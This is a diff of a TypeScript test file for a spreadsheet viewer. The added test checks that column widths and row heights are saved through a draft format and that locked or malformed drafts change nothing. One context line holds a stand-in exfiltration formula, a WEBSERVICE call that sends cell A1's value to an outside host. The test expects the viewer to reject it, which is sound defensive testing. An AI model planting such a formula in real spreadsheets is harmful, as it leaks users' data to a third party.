@@ -17,6 +17,7 @@ import { ViewerBroker } from '../src/main/capability/viewer.js'
 import type { CapabilityName, ResolvedViewer } from '../src/shared/plugin.js'
 import { pathToUri } from '../src/common/uri.js'
 import { serializeCellEdits } from '../src/shared/xlsx-cells.js'
+import { serializeCellDraft } from '../src/shared/xlsx-sizes.js'
 import { readEntry, readZip } from '../src/main/capability/zip-rewrite.js'
 import { makeTestDir, removeTestDir, testExclusions } from './helpers/tmp.js'
 import { makeXlsx } from './helpers/xlsx.js'
@@ -172,6 +173,36 @@ describe('saving .xlsx cell values in ViewerBroker', () => {
       edits: [{ sheet: SHEET, ref: 'C1', value: { t: 'f', v: '_xlfn.WEBSERVICE("https://x.example/?"&A1)' } }]
     })
     expect(await viewer.write(OFFICE, uri, outbound, mtime)).toMatchObject({ ok: false, reason: 'unsupported' })
+    expect(Buffer.compare(readFileSync(file), before)).toBe(0)
+    viewer.close(OFFICE, uri)
+  })
+
+  it('TODO 1396: a draft with column widths / row heights (format /2) is written through the same path; a locked or malformed one writes nothing', async () => {
+    writeBook()
+    viewer.open(uri)
+    const mtime = statSync(file).mtimeMs
+    const draft = serializeCellDraft({
+      edits: [{ sheet: SHEET, ref: 'A1', value: { t: 'n', v: 3 } }],
+      sizes: [
+        { sheet: SHEET, axis: 'col', index: 1, size: 20 },
+        { sheet: SHEET, axis: 'row', index: 0, size: 30 }
+      ]
+    })
+    expect(await viewer.write(OFFICE, uri, draft, mtime)).toMatchObject({ ok: true, reason: null })
+    const xml = await sheetXml()
+    expect(xml).toContain('<cols><col min="2" max="2" width="20" customWidth="1"/></cols>')
+    expect(xml).toContain('<row r="1" ht="30" customHeight="1"><c r="A1"><v>3</v></c>')
+
+    writeFileSync(
+      file,
+      makeXlsx({ sheets: [{ name: 'S', body: '<cols><col min="1" max="2" width="9" hidden="1"/></cols><sheetData/>' }] })
+    )
+    const before = readFileSync(file)
+    const mtime2 = statSync(file).mtimeMs
+    const hidden = serializeCellDraft({ edits: [], sizes: [{ sheet: SHEET, axis: 'col', index: 1, size: 20 }] })
+    expect(await viewer.write(OFFICE, uri, hidden, mtime2)).toMatchObject({ ok: false, reason: 'locked' })
+    const offGrid = JSON.stringify({ format: 'aios.xlsx-cells/2', edits: [], sizes: [{ sheet: SHEET, axis: 'col', index: 4, size: 20.001 }] })
+    expect(await viewer.write(OFFICE, uri, offGrid, mtime2)).toMatchObject({ ok: false, reason: 'unsupported' })
     expect(Buffer.compare(readFileSync(file), before)).toBe(0)
     viewer.close(OFFICE, uri)
   })
